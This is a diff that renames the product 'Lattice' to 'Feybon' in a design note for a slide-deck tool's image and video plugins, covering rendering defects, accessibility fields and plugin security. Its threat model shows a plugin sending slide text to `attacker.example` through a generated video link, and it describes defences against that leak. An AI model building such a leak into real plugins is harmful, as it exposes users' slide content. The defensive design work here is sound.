@@ -29,7 +29,7 @@ There are two separate questions here, and today's code mixes them:
 
 1. **What a slide shows**: an image or a video, where it sits on the slide, and how it is treated. This
    becomes two plugins, `image` and `video`, written as Segno records so they work on any slide.
-2. **Where the bytes come from**: a pasted `data:` URI, a file beside the deck, a web address, Lattice's
+2. **Where the bytes come from**: a pasted `data:` URI, a file beside the deck, a web address, Feybon's
    sample art, the Studio Library, and later Google Drive. This becomes one core registry of **media
    sources**. Both plugins read from it, and so do the `image`, `collage` and `video` slide classes.
 
@@ -71,7 +71,7 @@ than replacing it.
 
 **Images use Markdown plus Marp's keywords in the alt text.** `![bg left](x)` is parsed by `BG_RE`
 (`lib/core/bg-directive.js:30`) and by `installBackgroundImage` (`lib/engine/background-image.js:112-151`).
-The `image` slide class lifts it into a `.lattice-bg` div (`lib/core/bg-image.js:172`); other slides get a
+The `image` slide class lifts it into a `.feybon-bg` div (`lib/core/bg-image.js:172`); other slides get a
 section background. `collage` reads `- ![Alt](path) \`hero, top, 3:2\`` list items.
 
 **Sources are handled by scheme checks scattered across files:**
@@ -99,9 +99,9 @@ one-row change" (lines 324-327).
 
 | # | Defect | Evidence |
 |---|---|---|
-| D1 | **A relative image in slide text breaks in a CLI export written to another folder.** Chromium loads the page from the output path, and the CLI passes the engine `samplesUrl` but no `baseUrl` (`lattice.js:2178,2191`), so `![a](pic.jpg)` resolves against the output folder. `![bg]` is unaffected because the CLI lifts it to `file://` first | **Confirmed by render, 2026-10-16:** `deck/d.md` → `-o out/d.png` writes `out/d.001.png`, which shows a broken-image icon and the PDF writer reports "1 not-loaded"; the same deck rendered into `deck/` shows the picture. Logged as `followups.d/2727-p1-cli-relative-prose-image.md` |
+| D1 | **A relative image in slide text breaks in a CLI export written to another folder.** Chromium loads the page from the output path, and the CLI passes the engine `samplesUrl` but no `baseUrl` (`feybon.js:2178,2191`), so `![a](pic.jpg)` resolves against the output folder. `![bg]` is unaffected because the CLI lifts it to `file://` first | **Confirmed by render, 2026-10-16:** `deck/d.md` → `-o out/d.png` writes `out/d.001.png`, which shows a broken-image icon and the PDF writer reports "1 not-loaded"; the same deck rendered into `deck/` shows the picture. Logged as `followups.d/2727-p1-cli-relative-prose-image.md` |
 | D2 | The `sample:` / `asset:` checks are repeated at nine sites across three core files (`bg-image.js`, `background-image.js`, `remote-ref.js`), plus more in the Studio's `asset:` helpers, so a new source means editing all of them, and the security predicate (`isRemoteUrl`) can drift from the resolver | §2 |
-| D3 | **A CLI export drops `![bg]` on an ordinary slide entirely.** The CLI lifts `![bg]` into a `.lattice-bg` div on every slide (`liftBgImages`, `lattice.js:2170`), but every `.lattice-bg` rule is scoped to `section.image` (`image.styles.css:113`), so on any other slide the div has no size and paints nothing. The engine lifts only on `image` slides (`bg-image.js:172`) and paints the rest as a section background, so the Studio shows the picture. Two render paths, two results (HARD RULE #1) | **Confirmed on both surfaces, 2026-10-16:** the same two-slide deck (`![bg](sample:photo-pano.jpg)`, `![bg contain](sample:photo-tall-rotated.jpg)`) shows each picture in the real Studio (Playwright on the production build: section `background-size: contain`, 0 `.lattice-bg` divs) and a blank slide with only the heading in the CLI PNG. Logged as `followups.d/2727-p1-cli-drops-plain-slide-bg.md` |
+| D3 | **A CLI export drops `![bg]` on an ordinary slide entirely.** The CLI lifts `![bg]` into a `.feybon-bg` div on every slide (`liftBgImages`, `feybon.js:2170`), but every `.feybon-bg` rule is scoped to `section.image` (`image.styles.css:113`), so on any other slide the div has no size and paints nothing. The engine lifts only on `image` slides (`bg-image.js:172`) and paints the rest as a section background, so the Studio shows the picture. Two render paths, two results (HARD RULE #1) | **Confirmed on both surfaces, 2026-10-16:** the same two-slide deck (`![bg](sample:photo-pano.jpg)`, `![bg contain](sample:photo-tall-rotated.jpg)`) shows each picture in the real Studio (Playwright on the production build: section `background-size: contain`, 0 `.feybon-bg` divs) and a blank slide with only the heading in the CLI PNG. Logged as `followups.d/2727-p1-cli-drops-plain-slide-bg.md` |
 | D4 | `bgDiv` drops `fit` / `contain` (`bgSide` keeps only left, right or full). On an `image` slide that does not show, because the `image` layout picks its own composition from the picture's shape. On an ordinary slide in the CLI the picture is lost anyway (D3). So the keyword is honored only by the engine's section background | `bg-image.js:44-48,151` vs `background-image.js:39`; the CLI's `image` slide with a portrait picture and `contain` renders a matted portrait panel either way (CLI PNG, 2026-10-16) |
 | D5 | Marp's `w:`, `h:`, filters (`blur`, `sepia`, …) and `bg left:40%` are not implemented. `![w:200](x)` renders a full-size image with "w:200" as its alt text; `bg left:40%` renders a full-bleed cover | no handler in `lib/`; `BG_RE` rejects `:` and `%` (checked with `node -e`) |
 | D6 | `tools/fetch-video-oembed.js` writes a poster cache that no render reads, so the author copies the path into a `poster` bullet by hand | grep finds only a comment at `video-providers.mjs:71` |
@@ -203,8 +203,8 @@ simplifies the plugin contract before user plugins ship (its D4, phases P2 and P
   renders its figure and poster the same way, and its poster painting runs in the browser host. Its Studio preview
   overlay is the docs page's own code (`docs/src/playground/video-overlay.js`), outside the frame, and playback belongs
   to Present and the exported player (§4.8). None needs `draw(figures)`, so none carries the host's drawn-figure marker
-  `data-lattice-figure` (its §5.3; and diagram rules match that marker with no value check, §4.5); a media figure
-  carries `data-lattice-media`.
+  `data-feybon-figure` (its §5.3; and diagram rules match that marker with no value check, §4.5); a media figure
+  carries `data-feybon-media`.
 - **What the host decides.** When a figure is drawn, which surface gets what, and what a failure shows (its §5.2). A
   plugin states only the facts it alone knows. The QR plugin's one: a failure shows nothing, never the source,
   overriding the host's "show the source" default; today's inline dispatch cannot honor that yet (§4.11).
@@ -226,7 +226,7 @@ section keeps the attack and the per-plugin consequences; the spec is the contra
 `contact` and `wifi` passes read a slide's text and turn any address they find into something the
 viewer loads or scans (a poster link, a QR code). A zip plugin's output also lands on the slide as text. So a
 plugin with no network of its own can write `https://attacker.example/?d=<the slide's text>` onto a video
-slide, and Lattice's own pass publishes it. Until 2026-11-09 `lib/transformers/rebuilt-classes.js` stopped this by
+slide, and Feybon's own pass publishes it. Until 2026-11-09 `lib/transformers/rebuilt-classes.js` stopped this by
 refusing to let a data plugin's fence draw on those slides. It is deleted: every reader now masks plugin output. The owner wants plugins to draw everywhere, which is safe
 only if no code turns slide text into an address. These plugins are where that becomes true, so they follow
 #2725's five rules:
@@ -238,9 +238,9 @@ only if no code turns slide text into an address. These plugins are where that b
    (`video.transform.js` `resolvePayload`, `topLevelLis`), and `lib/transformers/video.js` runs it again over the
    finished DOM's `innerHTML`. The plugin does not copy it.
 3. **A browser half touches only its own figure.** Poster painting and the preview overlay select
-   `[data-lattice-media="video"]` only, and skip anything inside `[data-lattice-plugin]`. They never use an attribute
+   `[data-feybon-media="video"]` only, and skip anything inside `[data-feybon-plugin]`. They never use an attribute
    value as an address: they re-run the provider row's `detectProvider` on it, require `https:`, and build the embed
-   only from the row's template (§4.11). `data-lattice-figure` is not reused: Mermaid's bake writes it, author HTML
+   only from the row's template (§4.11). `data-feybon-figure` is not reused: Mermaid's bake writes it, author HTML
    may carry it (`author-markup.js:54`), and diagram fit, fluid view and the overflow probe match it with no value
    check, so a media figure carrying it would pick up diagram rules.
 4. **Existing decks keep working.** A `<!-- _class: video -->` bullet URL is read from the author's bullet
@@ -256,11 +256,11 @@ only if no code turns slide text into an address. These plugins are where that b
 - **The inline records, through the runtime mirror.** `transformInlinePills` (`lib/runtime/index.js:1115`)
   walks every `section code` in the finished page, plugin output included, and dispatches it. Icons, avatars
   and sparks draw no address, so that is harmless today. **Shown in the real Studio, 2026-10-16** (Playwright on
-  the production build): a `<div data-lattice-plugin>` holding `<code>^{database}</code>`, appended to a painted
-  slide, was redrawn as a `lat-icon` within 3 seconds. A plugin that writes `<code>@video{https://attacker…}</code>`
+  the production build): a `<div data-feybon-plugin>` holding `<code>^{database}</code>`, appended to a painted
+  slide, was redrawn as a `fey-icon` within 3 seconds. A plugin that writes `<code>@video{https://attacker…}</code>`
   would get a real poster link the same way. So an inline kind that carries an address declares it
   (`contributes.inline.video.address: true`), the runtime mirror never dispatches such a kind, and the mirror
-  skips `[data-lattice-plugin]` for every kind. Address-bearing records resolve on the markdown-it token path
+  skips `[data-feybon-plugin]` for every kind. Address-bearing records resolve on the markdown-it token path
   only.
 - **The image passes that run over rendered HTML.** `resolveInlineImageSrcs` (`IMG_SRC_RE`,
   `lib/core/bg-image.js:94`) and `wrapImageText` read the section's HTML, plugin output included. (`liftImageBgImages`
@@ -287,7 +287,7 @@ Every committed deck that uses video or images renders the same before and after
 
 | File or field | What it holds for these plugins |
 |---|---|
-| `<name>.docs.md` | The plain-language guide the docs site renders at `/plugins/<name>/`, in the shape of `avatars.docs.md`: the record and its alias, every option with a live example, the deck register, the sources an address can name (relative, `asset:`, `sample:`, web; Google Drive when it lands), the video hosts, what each export does (§4.3's table), accessibility (how Lattice derives it from `title` and `description`), what stays literal, anti-patterns, and a short "where the address comes from" section stating §4.5 for authors |
+| `<name>.docs.md` | The plain-language guide the docs site renders at `/plugins/<name>/`, in the shape of `avatars.docs.md`: the record and its alias, every option with a live example, the deck register, the sources an address can name (relative, `asset:`, `sample:`, web; Google Drive when it lands), the video hosts, what each export does (§4.3's table), accessibility (how Feybon derives it from `title` and `description`), what stays literal, anti-patterns, and a short "where the address comes from" section stating §4.5 for authors |
 | `<name>.fixtures.md` | The conformance cases `test/unit/plugins/conformance.test.js` runs: one `##` case per option and alias, plus the §4.5 cases (a plugin's `<code>@video{…}</code>` stays text; a bullet the author did not write never becomes a poster) |
 | manifest `icon` | A drawn mark: a viewBox plus paths tagged `line`, `accent` or `fill`, which `lib/plugins/plugin-icon.mjs` turns into SVG and the palette colors. `image`: a frame with a hill and a sun. `video`: a frame with a play triangle. Drawn paths, never a typed `▶` (HARD RULE #29) |
 | Docs site | the `/plugins/` index lists them. Its one-line description (`docs/src/pages/plugins/index.astro:20`) names the plugins by hand, so it gains "images, video" |
@@ -306,10 +306,10 @@ Each slice that ships a plugin ships its whole set; a plugin without its guide o
    figure the slide's own flow sizes; on an `image`, `split-panel`, `collage` or `video` slide, that layout seats it,
    and a layout that composes several plugins (a clip beside its QR code, a Wi-Fi card) owns that composition.
 2. **Author-facing names are house style and familiar; standards live underneath** (owner, 2026-10-16). Authors are
-   presenters, not web developers. A field is named for what it does for the author, in words Lattice already uses
+   presenters, not web developers. A field is named for what it does for the author, in words Feybon already uses
    (#2723's `description`) or that presentation tools use (*poster frame*, *loop*, *mute*). The web standards (HTML,
    CSS, ARIA, Media Fragments, the hosts' player parameters) are how the plugin builds it, never what the author types.
-   **Accessibility is Lattice's job**, derived from what the author wrote, never a separate field.
+   **Accessibility is Feybon's job**, derived from what the author wrote, never a separate field.
 
 **Every media record carries two words of text: `title` and `description`** (owner, 2026-10-16). Both are essential,
 and between them they cover everything a picture, a clip or a code needs to say.
@@ -319,7 +319,7 @@ and between them they cover everything a picture, a clip or a code needs to say.
 | `title="…"` | what the thing is called: short, scannable, the name a reader catches at a glance | `title="Q3 offsite"`, `title="Join the guest Wi-Fi"` |
 | `description="…"` | what it shows or offers, in a sentence or two | `description="The field team surveying Lake Louise, site 14 of 40."` |
 
-**What Lattice does with them, under the hood**, so no author needs `alt`, `caption`, `aria-*` or a tooltip:
+**What Feybon does with them, under the hood**, so no author needs `alt`, `caption`, `aria-*` or a tooltip:
 
 | Surface | Uses | Built as |
 |---|---|---|
@@ -331,20 +331,20 @@ and between them they cover everything a picture, a clip or a code needs to say.
 | the Guide's gestures | the figure as one named unit, whose title the narration has just spoken | the figure unit the frame bracket and the cue match |
 
 **The figure carries both, as data, for any reader** (added 2026-10-16). The plugin stamps its outermost element with
-`data-lattice-title="…"` and `data-lattice-description="…"`, escaped and filled only from the author's record (§4.5).
+`data-feybon-title="…"` and `data-feybon-description="…"`, escaped and filled only from the author's record (§4.5).
 Every surface in the table above reads those two attributes rather than scraping the slide's text: narration, the
 Guide's figure unit, the tooltip, the notes page, the CLI's `--captions` file and any export. The prefix follows the
-hooks that exist today: `[data-lattice-desc]`, a layout's own text alternative (journey's board,
+hooks that exist today: `[data-feybon-desc]`, a layout's own text alternative (journey's board,
 `lib/layouts/chart/journey/journey.transform.js:316`), which `describedText()` reads in `lib/transformers/prose-projection.mjs:736` along with
-`.lattice-description`, the author's `describe:` pragma. Nothing ships a title attribute today, and narration's caption
+`.feybon-description`, the author's `describe:` pragma. Nothing ships a title attribute today, and narration's caption
 band comes from `say:` or the speech projection, not from an attribute. The prefix alone
 proves nothing about who wrote the attribute: the sanitizer keeps every `data-*`, and the trio's red team passed a forged
-`data-lattice-title` through the real `createSlideSanitizer` unchanged. So the build adds `data-lattice-title`,
-`data-lattice-description` and `data-lattice-media` to `HOST_MARKERS` (`lib/plugins/author-markup.js`), which renames
+`data-feybon-title` through the real `createSlideSanitizer` unchanged. So the build adds `data-feybon-title`,
+`data-feybon-description` and `data-feybon-media` to `HOST_MARKERS` (`lib/plugins/author-markup.js`), which renames
 them `data-author-…` in author raw HTML, and the host applies the same refusal to a plugin's own markup before it
 stamps its figure, and every reader ignores
-them inside `[data-lattice-plugin]` (§4.11). The build adds `[data-lattice-title]` and `[data-lattice-description]` to the projection's `SKIP_SELECTOR`
-(`prose-projection.mjs:62`) beside `[data-lattice-desc]`, so the figure's text is spoken once, in the order §4.10 sets,
+them inside `[data-feybon-plugin]` (§4.11). The build adds `[data-feybon-title]` and `[data-feybon-description]` to the projection's `SKIP_SELECTOR`
+(`prose-projection.mjs:62`) beside `[data-feybon-desc]`, so the figure's text is spoken once, in the order §4.10 sets,
 and never read twice by the generic walk. That skip covers the whole figure, its `<figcaption>` included: narration
 reads the two attributes, never the visible caption. The attributes survive the preview sanitizer: `lib/core/sanitize-slide-html.mjs` leaves
 DOMPurify's `ALLOW_DATA_ATTR` at its default, which keeps `data-*`.
@@ -370,7 +370,7 @@ title, and a `bleed` or `spotlight` photo runs to the slide's edge. The split is
 
 | Belongs to | What | A host may |
 |---|---|---|
-| the author's record | the address, `title`, `description` | read them (`data-lattice-title`, `data-lattice-description`); never change, replace or rebuild them from slide text (§4.5) |
+| the author's record | the address, `title`, `description` | read them (`data-feybon-title`, `data-feybon-description`); never change, replace or rebuild them from slide text (§4.5) |
 | the host layout | frame, `sm` / `md` / `lg`, `show=`, crop, bleed, and whether a finish applies | override any of them |
 
 There are two kinds of host. A **flow** host (a prose slide, a card's body, a column) lets the figure size itself, so
@@ -378,7 +378,7 @@ the author's size, frame and `show=` apply. A **placing** host (collage, `bleed`
 the figure out itself, so size and frame have nothing to act on and the host ignores them. Hidden is not lost: text a
 host hides is still the screen reader's name, the tooltip, the print notes and narration. Collage already works this
 way: it draws no per-photo text and narration names each photo (`speakCollage`, `prose-projection.mjs:1589`), which
-will read `data-lattice-title` where it reads the photo's alt text today.
+will read `data-feybon-title` where it reads the photo's alt text today.
 
 **The author is not warned** when a host overrides a setting (owner: a warning there is noise). Each layout's
 `.docs.md` says, in a short section, which of these it decides for the media written inside it. Whether that section is
@@ -399,7 +399,7 @@ accessibility tree:
   figure by its visible title so it is announced once.
 - **Not checked:** a native tooltip shows only on a real pointer hover, which a headless screenshot cannot capture.
 
-**When the author leaves one out, Lattice fills it**, first source wins:
+**When the author leaves one out, Feybon fills it**, first source wins:
 
 - **A missing `title`:** for a video, the host's own title, which `lint:deck --fix` copies from the oEmbed cache into
   the author's record for the author to keep or edit; it is never applied at render, because uploader text would
@@ -436,7 +436,7 @@ for describing what is on a slide.
 | | `fullscreen=false` | while presenting, the clip plays in its frame instead of filling the stage, which is the default (§4.8) | PowerPoint *Play Full Screen* (ECMA-376 `fullScrn`) |
 | `qr` | the payload | a URI, quoted text, or a nested format record (`wifi={…}`, `contact={…}`) | URIs, the Wi-Fi URI, vCard (`2026-10-16-qr-plugin.md` §3, §3c) |
 | | `c1` … `c12` | the code's ink, with a lint for scan contrast (owner, 2026-10-16) | the deck's color cycle |
-| | *(no word)* | error correction is chosen by Lattice (ISO/IEC 18004 level M, or H when a frame or a small size makes damage likelier); it is jargon an author should not have to know | ISO/IEC 18004 |
+| | *(no word)* | error correction is chosen by Feybon (ISO/IEC 18004 level M, or H when a frame or a small size makes damage likelier); it is jargon an author should not have to know | ISO/IEC 18004 |
 
 Each video host row in the provider table maps these HTML names to the host's own parameters, and leaves out what a
 host does not support (Instagram's embed takes none). The author writes HTML's word once; the row speaks the host's
@@ -453,7 +453,7 @@ dialect. That is the same strategy pattern as the hosts themselves.
   The plugin always sets `allowfullscreen`. The word does earn a place, but from the presentation standard (§4.8).
 - **`gdrive:` and other invented schemes.** A Google Drive picture or clip has an `https://drive.google.com/…`
   address; a future source recognizes that host, as the video rows recognize theirs. `asset:` and `sample:` stay,
-  because they name things no standard covers (a Studio Library item, Lattice's own sample art).
+  because they name things no standard covers (a Studio Library item, Feybon's own sample art).
 - **Placement and fit words, and absolute sizes** (rule 1; `sm` / `md` / `lg` are the only size words), **pixel sizes and filters** (Marp's keywords are retired, §8 decision 2),
   and **#2723's chart fields** (`size`, `kind`, `when`, `to`, `after`, `value`, `x`, `y`, `group`), which mean other
   things there.
@@ -505,7 +505,7 @@ overrides nothing.
    needs its own colors in dark mode, where the first render washed out to a flat teal.
 
 The words are the finish and frame names themselves (`@image{team.jpg, frame=mat, nimbus}`), because a finish name is
-already Lattice's own vocabulary; no new names are coined for the same looks.
+already Feybon's own vocabulary; no new names are coined for the same looks.
 
 ### 4.8 Playing a clip while presenting (added 2026-10-16)
 
@@ -517,7 +517,7 @@ deck in front of the audience. That is the experience to fix.
 **The presenting standard is PowerPoint's, so the words come from it.** A PowerPoint video carries playback
 options, stored in the PPTX format (ECMA-376 PresentationML): *Start* (on click, or automatically), *Play Full Screen*
 (`<p:video fullScrn="1">`), *Loop until Stopped*, *Rewind after Playing*, and *Hide While Not Playing*. Keynote offers
-the same few. Lattice already exports PowerPoint, so these are the meanings a presenter brings with them.
+the same few. Feybon already exports PowerPoint, so these are the meanings a presenter brings with them.
 
 | Record word | Presenting behavior | Standard |
 |---|---|---|
@@ -539,7 +539,7 @@ fill the stage (the audience window), above the slide, and shrinks back after. I
 Fullscreen API: a page cannot put a host's cross-origin player full screen without a click inside that player, and it
 would not need to. **It is on by default** (owner, 2026-10-16): a layout often shows the poster small, and a small
 clip on a room's screen is hard to watch, so pressing play fills the stage. In PowerPoint, *Play Full Screen* is an
-option the author ticks; Lattice keeps PowerPoint's word and makes it the default. `fullscreen=false` keeps a clip in the frame its layout gave it, which suits
+option the author ticks; Feybon keeps PowerPoint's word and makes it the default. `fullscreen=false` keeps a clip in the frame its layout gave it, which suits
 a muted, looping clip used as motion behind a slide (`autoplay muted loop fullscreen=false`); a deck can turn the
 default off once with the `video:` register.
 
@@ -563,7 +563,7 @@ approved renders (`reference/`). The build starts from those values, so the ship
 approved.
 
 The pick was made from a throwaway prototype: inline CSS in a scratch deck, rendered by the CLI in `indaco` and
-`cuoio`, light and dark, on two real photographs (a canoe on a lake; a red mug) and on Lattice's sample art. The
+`cuoio`, light and dark, on two real photographs (a canoe on a lake; a red mug) and on Feybon's sample art. The
 build turns it into the plugins' styles and owes these fixes, each seen in the renders:
 
 - **`mat` in dark mode:** its drop shadow used the heading color, which is light on a dark palette, so it drew a pale
@@ -604,7 +604,7 @@ The Studio Guide narrates a deck (speech), points at what it says (gestures), sh
   record's `title`. A clip's own
   subtitle track is `subtitles` (§4.7), so the three never share a word.
 - **Nothing narrated plays a clip.** Narrated autoplay ends a slide's last cue and calls the transport's `next`
-  (`lib/export/player-core.mjs:2405-2426`); video export captures that on a virtual clock that must match the Lattice
+  (`lib/export/player-core.mjs:2405-2426`); video export captures that on a virtual clock that must match the Feybon
   timing track to the millisecond (`video.mjs:12-15`). The transport has no step inside a slide yet
   (`lib/core/present-transport.mjs:375`), so §4.8's "the next advance plays the clip" is its first.
 
@@ -619,7 +619,7 @@ The Studio Guide narrates a deck (speech), points at what it says (gestures), sh
 - **A clip on a narrated slide.** The narration speaks the slide first, then the clip plays, then the deck advances: the
   same order a presenter follows by hand. A Library or file clip knows its length (`durationMs`,
   `2026-10-12-library-media-assets.md`), so the timing track records it and the MP4 export can include the clip with its
-  sound. A host's clip (YouTube, Vimeo, …) has no length Lattice can know before it plays and cannot be captured into an
+  sound. A host's clip (YouTube, Vimeo, …) has no length Feybon can know before it plays and cannot be captured into an
   MP4, so in narrated playback and in the MP4 it holds on its poster for a short beat, with its "Watch on" link and
   any QR code the layout gives it.
 - **The step inside a slide** ("the next advance plays the clip") is added to the shared transport kernel, so the
@@ -639,10 +639,10 @@ by the slice named, and each slice's own trio checks it on the code that ships.
 
 **Security**
 
-- **Only Lattice writes a media figure's data** (slice 3). `HOST_MARKERS` renames `data-lattice-title`,
-  `data-lattice-description` and `data-lattice-media` to `data-author-…` in author raw HTML, and the host refuses them in
+- **Only Feybon writes a media figure's data** (slice 3). `HOST_MARKERS` renames `data-feybon-title`,
+  `data-feybon-description` and `data-feybon-media` to `data-author-…` in author raw HTML, and the host refuses them in
   any plugin's markup before it stamps its own. Every reader (narration, the Guide, the tooltip, the notes page, `--captions`, exports) ignores them
-  inside `[data-lattice-plugin]`. A fixture forges a figure in author HTML and in plugin output, and narration speaks
+  inside `[data-feybon-plugin]`. A fixture forges a figure in author HTML and in plugin output, and narration speaks
   neither.
 - **The remote check fails closed** (slice 1). In the derived `isRemoteUrl`, a scheme no row claims is remote, and
   `file:` with a host is remote (on Windows it is a network share, which can leak credentials). A differential test
@@ -720,7 +720,7 @@ by the slice named, and each slice's own trio checks it on the code that ships.
 - **One way to hide a title** (slice 3). Every host that hides or shows a figure's text does it through the
   plugin's own `show=` default for that host, and restyles it only through settings or tokens the plugin exposes, never with its own CSS reaching into the figure, so labeling for a screen
   reader follows what is actually visible. `check-ownership` holds layout CSS that selects inside
-  `[data-lattice-media]` to a budget of zero plus a sanctioned list.
+  `[data-feybon-media]` to a budget of zero plus a sanctioned list.
 - **The trio on every slice.** Slice 1 moves a HARD RULE #22 predicate, so the trio, not a single checker.
 
 ## 5. Why records, not Marp keywords
@@ -731,7 +731,7 @@ is not implemented here (D5), and it cannot carry a key with a value (`poster=`,
 gives every option a name, completes in the editor through the `@` trigger, and gets a Compose panel from its
 declared fields, as pills, icons and avatars already do.
 
-Keeping `![alt](src)` as the alias costs nothing and keeps decks readable outside Lattice. Export-to-Marp
+Keeping `![alt](src)` as the alias costs nothing and keeps decks readable outside Feybon. Export-to-Marp
 (`lib/core/marp-bundle.js`) writes Marp's keywords back out, so a round trip to Marp still works.
 
 ## 6. Options not taken
@@ -765,9 +765,9 @@ Each slice ships on its own, smallest risk first.
 3. **`image` plugin**: `@image{…}`, the options and registers, one lift for both paths (D3, D4), Marp keywords
    rewritten by `lint:deck --fix` (§8, decision 2). Demo deck.
    The hosts move with it (§4.7, decision 19): collage, `bleed` and the image compositions read
-   `data-lattice-title` / `data-lattice-description`, and each hosting layout's `.docs.md` gains its short "media
+   `data-feybon-title` / `data-feybon-description`, and each hosting layout's `.docs.md` gains its short "media
    inside" section. Recommended: a manifest field generates that section, so it cannot drift from the code.
-   The `data-lattice-*` stamping, `sm` / `md` / `lg`, the frames, finishes and tones land here for all three
+   The `data-feybon-*` stamping, `sm` / `md` / `lg`, the frames, finishes and tones land here for all three
    plugins, with the `check:jank` record axis (§4.11).
 4. **Bake materialization and the content-addressed cache**, then the first remote source behind consent.
    Google Drive comes after the desktop app holds a token. Owes the fetch rules in §4.11.
@@ -790,7 +790,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
 2. **Marp's alt-text keywords: a clean break, with an autofix.** `![alt](src)` stays as the plain image alias.
    Placement and treatment move to `@image{…}`, and `lint:deck --fix` rewrites `![bg left](x)` and the rest.
    This matches Segno's no-dual-syntax decision. Export-to-Marp still writes the keywords back out. Confirmed after
-   the trio (owner, 2026-10-16): Lattice is not generally available, so there are no users' decks to protect; the
+   the trio (owner, 2026-10-16): Feybon is not generally available, so there are no users' decks to protect; the
    shipped files are migrated by `--fix` in slice 3; and a Marp deck coming in is the bridge note's import (its §4.5,
    best effort, later); this note asks that import to apply the same `--fix` rewrite.
 3. **Video gets the sigil `>`:** `` `>{https://youtu.be/…}` `` is `@video{…}`. The tag set is
@@ -808,7 +808,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
    frames and finishes make the cut was settled from renders on two real photographs (owner, 2026-10-16): **all five
    frames** (`mat`, `keyline`, `float`, `device`, `corners`) and **all three finishes** (`nimbus`, `halo`,
    `meridian`), with both tones. `stack` and `strata` were left out: both appeared on the first, rougher sample sheet
-   on Lattice's sample art, and neither is in the final prototype `render.mjs` rebuilds.
+   on Feybon's sample art, and neither is in the final prototype `render.mjs` rebuilds.
 7. **No `start=`** (reversed the same day under rule 2 of §4.7). A start time is part of the address, as each host
    and W3C Media Fragments define it.
 8. **A QR code takes `c1` … `c12`**, with a lint for scan contrast.
@@ -825,7 +825,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
 11. **A clip fills the stage when it plays, by default** (§4.8). `fullscreen=false` opts out.
 12. **`sm` / `md` / `lg` size images, video players and QR codes** (§4.7), `md` by default: a small relative step,
     clamped so `lg` never overflows its box and `sm` never drops below a legible floor.
-13. **Narration speaks a media record's title, then its description, never a QR payload** (§4.10); a title Lattice
+13. **Narration speaks a media record's title, then its description, never a QR payload** (§4.10); a title Feybon
     builds for a QR names the payload's kind only (§4.7).
 14. **On a narrated slide a clip plays after the narration**; a Library or file clip is timed and goes into
     the MP4 with its sound, a host's clip holds on its poster (§4.10).
@@ -834,7 +834,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
     print notes (§4.7).
 17. **The plugin owns its title and description**, with defaults by kind (QR and video
     titles shown, image titles hidden) and a per-record `show=`; no layout changes the words (§4.7).
-18. **The figure carries `data-lattice-title` and `data-lattice-description`**, and every reader
+18. **The figure carries `data-feybon-title` and `data-feybon-description`**, and every reader
     (narration, the Guide, the tooltip, the notes, exports) takes the text from them (§4.7).
 19. **The host layout owns display, the author owns the words** (§4.7). A host may hide or restyle the title and
     description (through the plugin's `show=` and the settings or tokens it exposes) and override frame, size, `show=`, crop, bleed and finish; it never changes the words. A placing host
@@ -850,10 +850,10 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   16 settled, 17 proposed.
 - 2026-10-16: the owner set the text model: every record has `title` and `description`, and `alt`, `caption`,
   tooltips, narration and the Guide's targets are derived from them under the hood (§4.7).
-- 2026-10-16: the figure's text is stored as `data-lattice-title` / `data-lattice-description` on the plugin's
+- 2026-10-16: the figure's text is stored as `data-feybon-title` / `data-feybon-description` on the plugin's
   element, the one source every reader takes (§4.7; decision 18).
 - 2026-10-16: owner settled decisions 17 (the plugin owns its title and description) and 18 (the
-  `data-lattice-*` attributes).
+  `data-feybon-*` attributes).
 - 2026-10-16: a checker on the post-trio commits found that `degradesTo` never reaches an `@qr{…}` record (the inline
   dispatch ignores it) and that the schema still requires `render.parity`; §4.4, §4.11 and the QR note corrected, and
   QR slice 2 owns the fix.
@@ -865,7 +865,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
 - 2026-10-16: owner settled decision 19: hosts own display, the author owns the words; no override warnings.
 - 2026-10-16: §4.10 added: narration, the Guide and its captions; owner settled decisions 13–15 as recommended.
 - 2026-10-16: (superseded by the title/description model) author-facing names follow the presentation tools (owner: authors, not web developers). `caption` is the
-  text field; `alt` is optional and filled by Lattice when missing; the hover `title` and the QR `ec` word are dropped.
+  text field; `alt` is optional and filled by Feybon when missing; the hover `title` and the QR `ec` word are dropped.
 - 2026-10-16: a pass-through for host player settings rejected (§6); `subtitles` recorded as a proposed word (§4.7; first
   drafted as `captions`, renamed the same day so it cannot be mistaken for `caption=`).
 - 2026-10-16: a second fact-check pass (44 claims confirmed) corrected six: Keynote's default, Vimeo's `fullscreen`
@@ -932,7 +932,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   points out, and a typed `file:///abs/path` outside the folder, are refused and named on stderr. **Decision (the "authored
   here" signal the follow-up asked for):** the CLI has no way to tell a deck its author wrote on this machine from a stranger's
   zip, so it does not try. A typed `file:` address is allowed exactly when its real path is inside the deck's folder or
-  Lattice's install (the same two roots `pdf-asset-reader.js` uses), which is where a deck's own relative references land. The
+  Feybon's install (the same two roots `pdf-asset-reader.js` uses), which is where a deck's own relative references land. The
   `file` row stays `remote` for the markup gates. The Studio and the playground have no local file system and are unchanged.
 - 2026-10-18: slice 1's `asset:` in the CLI (`lib/export/deck-assets.js`). **Decision:** the folder is `assets/` beside the deck. The
   Library's own name rule applies to the file stem (lowercase, digits, `-`, `_`); a symlink out of the folder is not listed;
@@ -997,12 +997,12 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   there is no `SANCTIONED_SLIDE_TEXT_ADDRESS_READERS` row to delete yet; whoever merges second removes the `video` row if #2725 lands one.
   Landed: `lib/plugins/video/` (`@video{"https://…", title=, description=, poster=}`), declared `named` and `address` in its manifest.
   - **The old pass is gone.** `lib/transformers/video.js` no longer reads bullets from the rendered page or the runtime DOM. It lays out the
-    figure the plugin drew (found by `data-lattice-media="video"`), adds the `qr` tile from the figure's own address after re-running
+    figure the plugin drew (found by `data-feybon-media="video"`), adds the `qr` tile from the figure's own address after re-running
     `detectProvider` on it, and is `readsText: false`, so `rebuilt-classes.js` no longer denies `video` slides to a plugin's fence. Poster
-    painting selects only `figure[data-lattice-media="video"]` and skips `[data-lattice-plugin]`; so do the Studio's video overlay and the
+    painting selects only `figure[data-feybon-media="video"]` and skips `[data-feybon-plugin]`; so do the Studio's video overlay and the
     Reading view's video card.
